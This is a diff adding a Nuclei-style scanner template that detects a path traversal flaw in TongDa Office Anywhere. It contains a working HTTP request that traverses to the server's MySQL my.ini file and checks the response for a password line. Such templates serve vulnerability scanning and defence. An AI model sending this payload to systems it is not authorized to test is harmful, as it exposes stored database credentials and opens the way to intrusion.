@@ -1,0 +1,43 @@
+id: tongda-path-traversal
+name: Office Anywhere TongDa - Path Traversal
+author: pikpikcu
+severity: critical
+description: Office Anywhere (OA) is susceptible to path traversal vulnerabilities which can be leveraged to perform remote code execution.
+tags:
+- tongda
+- lfi
+- vuln
+- nuclei
+references:
+- https://github.com/jas502n/OA-tongda-RCE
+info:
+  cwe-id: CWE-23
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /ispirit/interface/gateway.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    json={"url":"/general/../../mysql5/my.ini"}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '[mysql]'
+    - password=
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
